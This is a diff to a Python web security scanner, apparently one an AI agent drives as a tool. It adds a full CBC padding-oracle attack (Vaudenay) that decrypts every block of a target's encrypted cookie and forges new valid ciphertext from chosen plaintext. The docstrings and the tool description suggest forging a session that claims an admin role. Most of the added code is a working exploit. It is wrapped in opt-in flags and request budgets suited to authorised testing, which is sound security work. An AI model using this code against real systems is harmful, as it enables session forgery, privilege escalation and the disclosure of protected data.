@@ -23,6 +23,7 @@ import base64
 import hashlib
 import hmac
 import json
+import os
 import pickle
 import re
 import time
@@ -986,7 +987,107 @@ def sequential_idor(read: Callable[[str], Resp], ids: list, repeats: int = 1) ->
                         f"the same session read {len(hits)} of {len(ids)} ids with pairwise-distinct 2xx content: one account can read other accounts' private records")
 
 
-def padding_oracle(send: Callable[[str], Resp], cookie: str, block_size: int = 16, tries: int = 64, repeats: int = REPEATS) -> OracleResult:
+def _pkcs7_pad(data: bytes, block_size: int) -> bytes:
+    pad_len = block_size - (len(data) % block_size) or block_size
+    return data + bytes([pad_len]) * pad_len
+
+
+def _pkcs7_strip(data: bytes, block_size: int) -> bytes | None:
+    """None when `data` is not validly PKCS7-padded (a decrypt that recovered garbage, or a block_size the
+    attack guessed wrong) - never raises, since a caller may be reporting partial, possibly-wrong recovery."""
+    if not data or len(data) % block_size != 0:
+        return None
+    pad_len = data[-1]
+    if pad_len == 0 or pad_len > block_size or pad_len > len(data) or data[-pad_len:] != bytes([pad_len]) * pad_len:
+        return None
+    return data[:-pad_len]
+
+
+class _BudgetExhausted(Exception):
+    """Raised the instant the decrypt/forge request budget would be exceeded - never let a caller mistake a
+    budget cut-off partway through a byte for a real (wrong) plaintext byte."""
+
+
+def _vaudenay_decrypt_block(oracle: Callable[[bytes], bool], block_size: int, budget: list[int]) -> bytes:
+    """The classic CBC padding-oracle byte-at-a-time attack (Vaudenay 2002), against ONE target block.
+    `oracle(prev_candidate)` -> True if the 2-block message `prev_candidate + target` (target is closed over by
+    the caller, see `_oracle_for`) has valid PKCS7 padding, by the SAME differential signal `padding_oracle`'s
+    own single-byte confirm step already established (see `_oracle_for`). Returns I = D_k(target), the raw
+    per-byte intermediate value - XOR it with the REAL preceding ciphertext block to recover plaintext, or with
+    a CHOSEN block to forge a new ciphertext that decrypts to it (`_vaudenay_forge`). `budget` is a 1-element
+    list used as a shared, mutable request counter across a whole multi-block attack; raises _BudgetExhausted
+    the instant it would be exceeded, rather than silently stopping mid-byte with a half-determined value.
+    No real key, no real block cipher is ever touched by this function or its production caller - it is a
+    pure black-box attack on the CBC/PKCS7 structure, which is exactly why the budget is the real cost here,
+    not any cryptographic difficulty."""
+    intermediate = bytearray(block_size)
+    for pad in range(1, block_size + 1):
+        j = block_size - pad                      # byte position, counting back from the end of the block
+        prev = bytearray(block_size)
+        for k in range(j + 1, block_size):
+            prev[k] = intermediate[k] ^ pad        # force the already-recovered tail to decrypt to the padding value `pad`
+        found = None
+        for g in range(256):
+            if budget[0] <= 0:
+                raise _BudgetExhausted()
+            budget[0] -= 1
+            prev[j] = g
+            if not oracle(bytes(prev)):
+                continue
+            if pad == 1:          # classic false-positive: a byte further back also happening to look like "...\x02\x02"
+                if budget[0] <= 0:
+                    raise _BudgetExhausted()
+                budget[0] -= 1
+                probe = bytearray(prev)
+                probe[j - 1] ^= 0xFF               # a REAL pad=1 hit stays valid no matter what an earlier byte is
+                if not oracle(bytes(probe)):
+                    continue
+            found = g
+            break
+        if found is None:
+            raise ValueError(f"no valid-padding candidate found for byte position {j} (forcing pad {pad}) - the oracle signal may not be reliable here")
+        intermediate[j] = found ^ pad
+    return bytes(intermediate)
+
+
+def _vaudenay_decrypt(oracle_for: Callable[[bytes], Callable[[bytes], bool]], raw: bytes, block_size: int,
+                      budget: list[int]) -> tuple[list[bytes | None], bool]:
+    """`raw` = IV + C1..Cn. Decrypts every ciphertext block independently, from the LAST one backward (not
+    because later bytes matter more, but so a budget cut-off leaves a clean, honestly-labelled SUFFIX of real
+    bytes rather than an arbitrary, possibly-wrong mix). Returns (one entry per ciphertext block after the IV,
+    in original order - None where the budget ran out before that block was reached; a None can only ever be a
+    PREFIX of this list, never appear after a real entry, since recovery runs backward), and whether every
+    block was recovered. Never returns a guessed or partially-determined byte for a block the budget cut off
+    midway - that block's entry is None, not a wrong value."""
+    blocks = [raw[i:i + block_size] for i in range(0, len(raw), block_size)]
+    plaintext: list[bytes | None] = [None] * (len(blocks) - 1)
+    for i in range(len(blocks) - 1, 0, -1):
+        try:
+            intermediate = _vaudenay_decrypt_block(oracle_for(blocks[i]), block_size, budget)
+        except _BudgetExhausted:
+            return plaintext, False
+        plaintext[i - 1] = bytes(a ^ b for a, b in zip(intermediate, blocks[i - 1]))
+    return plaintext, True
+
+
+def _vaudenay_forge(oracle_for: Callable[[bytes], Callable[[bytes], bool]], plaintext: bytes, block_size: int,
+                    budget: list[int], rng: Callable[[int], bytes]) -> bytes:
+    """Encrypts `plaintext` (already PKCS7-padded by the caller) into IV+ciphertext that decrypts to it under
+    the target's own key, with no key ever read or guessed - the same oracle, run in reverse. Builds backward:
+    a random trailing block stands in for the final ciphertext block, then each earlier block is derived as
+    that block's intermediate value XOR the chosen plaintext for the position after it."""
+    if len(plaintext) % block_size != 0:
+        raise ValueError("plaintext must already be PKCS7-padded to a block_size multiple")
+    blocks = [plaintext[i:i + block_size] for i in range(0, len(plaintext), block_size)]
+    forged = [rng(block_size)]
+    for p in reversed(blocks):
+        intermediate = _vaudenay_decrypt_block(oracle_for(forged[0]), block_size, budget)
+        forged.insert(0, bytes(a ^ b for a, b in zip(intermediate, p)))
+    return b"".join(forged)
+
+
+def padding_oracle(send: Callable[[str], Resp], cookie: str, block_size: int = 16, tries: int = 64, repeats: int = REPEATS,
+                   full_decrypt: bool = False, forge_plaintext: bytes | None = None, max_oracle_requests: int = 4096) -> OracleResult:
     """`send(value)` resends the SAME request with `value` replacing `cookie` wherever it travels (a cookie, a token) and returns the
     response. `cookie` is the value as the target actually issued it: base64 of an IV (one block) followed by CBC ciphertext - a common
     home-grown "encrypt a value into a cookie/token" scheme (CWE-310, rolling your own crypto). The classic CBC padding-oracle attack
@@ -1001,7 +1102,20 @@ def padding_oracle(send: Callable[[str], Resp], cookie: str, block_size: int = 1
     answers like the untampered cookie AND at least one answers differently, and each of those two outcomes repeats on a second try of
     the SAME value - not network noise, a real content-dependent fork at decryption. Finding no split in `tries` samples is
     `not_confirmed`, never proof the check is safe: the rare valid-padding byte (on average 1 of 256) may simply not have been among
-    the ones tried this time."""
+    the ones tried this time.
+
+    `full_decrypt=True` (opt-in): once confirmed, recover the REAL plaintext of every ciphertext block of
+    `cookie` itself (Vaudenay's full byte-at-a-time attack, generalized here past the single confirming byte),
+    in `OracleResult.artifact['decrypted']` - still no key ever touched. `forge_plaintext` (opt-in, bytes):
+    additionally mint a BRAND NEW valid ciphertext that decrypts to chosen plaintext under the target's own
+    key, in `artifact['forged_value']` (base64, ready to send as a new cookie/token value) - this is the other
+    direction of the same attack (encrypt without the key), e.g. to forge `role=admin` into a home-grown
+    encrypted session value once its shape is known from a decrypt. Both share one hard, explicit budget,
+    `max_oracle_requests` (default 4096; spent from the scan's own request budget, not a separate pool - raise
+    `--max-requests` deliberately before asking for this). A budget cut-off during `full_decrypt` returns
+    whatever trailing blocks were fully recovered, honestly marked incomplete, never a guessed byte; one during
+    `forge_plaintext` returns no forged value at all, never a wrong one - every block of a forgery depends on
+    the one decrypted after it, so a forgery cannot be partially right."""
     try:
         raw = base64.b64decode(cookie, validate=True)
     except Exception:
@@ -1029,10 +1143,50 @@ def padding_oracle(send: Callable[[str], Resp], cookie: str, block_size: int = 1
         again = send(base64.b64encode(bytes(tampered)).decode())
         if differs(seen[mask], again):
             return OracleResult("not_confirmed", "cbc_padding_oracle", "the same single-byte tamper answered differently on a second try: not a reliable signal")
-    return OracleResult("confirmed", "cbc_padding_oracle",
-                        f"of {tries} single-byte flips tried at one position just before the final ciphertext block, {len(like_base)} answered "
-                        f"like the untampered cookie and {len(unlike_base)} answered differently, both outcomes reproducible on a second try: "
-                        "decryption reveals whether that block's padding is valid, enough to recover the plaintext one byte at a time without the key")
+    detail = (f"of {tries} single-byte flips tried at one position just before the final ciphertext block, {len(like_base)} answered "
+             f"like the untampered cookie and {len(unlike_base)} answered differently, both outcomes reproducible on a second try: "
+             "decryption reveals whether that block's padding is valid, enough to recover the plaintext one byte at a time without the key")
+    artifact: dict = {}
+    if full_decrypt or forge_plaintext is not None:
+        # Confirming the split already proved the oracle works at this ONE byte position; the full attack reuses
+        # that exact signal (the two response archetypes `seen` already captured - no new calibration request
+        # needed) to classify arbitrary 2-block messages as valid/invalid padding at any position, for any
+        # content - this is the only thing that makes the full Vaudenay attack (recover every block, or forge a
+        # brand new ciphertext) possible without ever touching a key. Expensive: up to 256, on average ~128,
+        # oracle requests PER BYTE (tries stop at the first valid hit) - `max_oracle_requests` is a hard, shared
+        # budget across everything this call does; it is spent from the scan's own request budget like any
+        # other request, so raise --max-requests deliberately before asking for this, never assume it is free.
+        valid_sig, invalid_sig = seen[like_base[0]], seen[unlike_base[0]]
+
+        def oracle_for(target: bytes) -> Callable[[bytes], bool]:
+            def classify(prev_candidate: bytes) -> bool:
+                resp = send(base64.b64encode(prev_candidate + target).decode())
+                return not differs(valid_sig, resp)        # closer to the known-valid archetype than not: treat as valid
+            return classify
+
+        budget = [max(0, max_oracle_requests)]
+        if full_decrypt:
+            per_block, complete = _vaudenay_decrypt(oracle_for, raw, block_size, budget)
+            recovered = [b for b in per_block if b is not None]
+            joined = b"".join(recovered)
+            artifact["decrypt_complete"] = complete
+            if complete:
+                unpadded = _pkcs7_strip(joined, block_size)
+                artifact["decrypted"] = unpadded.decode("utf-8", "replace") if unpadded is not None else None
+                artifact["decrypted_hex"] = joined.hex()
+                if unpadded is None:
+                    artifact["decrypt_note"] = "recovered bytes did not end in valid PKCS7 padding - block_size may be wrong, or something else went wrong"
+            else:
+                artifact["decrypted_partial_hex"] = joined.hex()
+                artifact["decrypt_note"] = (f"budget exhausted after recovering the last {len(recovered)} of {len(per_block)} plaintext block(s) - "
+                                            "the missing leading block(s) are not guessed, not included; raise max_oracle_requests to recover them")
+        if forge_plaintext is not None:
+            try:
+                forged = _vaudenay_forge(oracle_for, _pkcs7_pad(forge_plaintext, block_size), block_size, budget, os.urandom)
+                artifact["forged_value"] = base64.b64encode(forged).decode()
+            except _BudgetExhausted:
+                artifact["forge_note"] = "budget exhausted before the forged ciphertext could be completed - no partial or wrong value returned"
+    return OracleResult("confirmed", "cbc_padding_oracle", detail, artifact=artifact)
 
 
 KINDS = ("reflection", "sql_boolean", "cross_identity_read", "cross_identity_write", "missing_role_check", "csrf_missing", "race_condition", "boundary_value_accepted",
@@ -1242,7 +1396,14 @@ def oracle_tool(http):
             block_size = int(args.get("block_size") or 16)
             tries = max(8, min(int(args.get("tries") or 64), 128))
             body, as_form = args.get("body") or {}, bool(args.get("form"))
-            res = padding_oracle(lambda v: call(who, method, path, body, ids, as_form=as_form, cookie={cookie_name: v}), cookie_value, block_size, tries)
+            full_decrypt = bool(args.get("full_decrypt"))
+            forge_plaintext = args.get("forge_plaintext")
+            max_oracle_requests = max(0, min(int(args.get("max_oracle_requests") or 4096), 20000))
+            if forge_plaintext is not None and not isinstance(forge_plaintext, str):
+                raise ValueError("padding_oracle's forge_plaintext must be a string (the plaintext to forge into a new, validly-encrypted value)")
+            res = padding_oracle(lambda v: call(who, method, path, body, ids, as_form=as_form, cookie={cookie_name: v}), cookie_value, block_size, tries,
+                                 full_decrypt=full_decrypt, forge_plaintext=forge_plaintext.encode() if forge_plaintext is not None else None,
+                                 max_oracle_requests=max_oracle_requests)
         elif kind == "sequential_idor":
             id_list = args.get("ids")
             if not isinstance(id_list, list) or len(id_list) < 2 or "{id}" not in path:
@@ -1333,7 +1494,14 @@ def oracle_tool(http):
                 "reveals, directly or indirectly, whether that tamper left PKCS7 padding valid; confirmed only if tries split into both an "
                 "answers-like-the-original class and an answers-differently class, each reproducible on a second try - this proves the plaintext can "
                 "be recovered one byte at a time without the key (CWE-310), nothing else; needs path, cookie_name, cookie_value; block_size default 16, "
-                "tries default 64 (bounded sampling, not a full search - may still miss a real oracle and answer not_confirmed). Costs up to ~70 requests). "
+                "tries default 64 (bounded sampling, not a full search - may still miss a real oracle and answer not_confirmed). Costs up to ~70 requests. "
+                "OPT-IN, only after it confirms, and only when you have deliberately raised the request budget for it: full_decrypt=true recovers the "
+                "REAL plaintext of every block of cookie_value itself, in the result's artifact.decrypted; forge_plaintext='...' additionally mints a "
+                "BRAND NEW valid ciphertext that decrypts to chosen text under the target's own key (no key ever touched), in artifact.forged_value, "
+                "base64, ready to send as a new cookie/token value - e.g. forge a home-grown encrypted session into claiming a different role once you "
+                "know its plaintext shape from a decrypt. Both cost up to ~128 requests PER BYTE PER BLOCK (256 in the worst case) against "
+                "max_oracle_requests (default 4096, capped 20000) - spent from THIS SCAN's own request budget, not a separate pool: do not reach for "
+                "either unless --max-requests was raised enough to afford it, and never as a default first move). "
                 "A confirmed result makes a finding that cites its request_ids `exploited`; not_confirmed is not proof of safety. Costs 4 to 25 requests.",
                 _schema(kind={"type": "string", "enum": list(KINDS)}, path={"type": "string"}, param={"type": "string", "optional": True},
                         method={"type": "string", "enum": ["GET", "POST", "PUT", "PATCH", "DELETE"], "optional": True}, base_value={"type": "string", "optional": True},
@@ -1352,4 +1520,6 @@ def oracle_tool(http):
                         ids={"type": "array", "items": {"type": "string"}, "optional": True},
                         cookie_name={"type": "string", "optional": True}, cookie_value={"type": "string", "optional": True},
                         block_size={"type": "string", "optional": True}, tries={"type": "string", "optional": True},
+                        full_decrypt={"type": "boolean", "optional": True}, forge_plaintext={"type": "string", "optional": True},
+                        max_oracle_requests={"type": "string", "optional": True},
                         target_path={"type": "string", "optional": True}), handler)
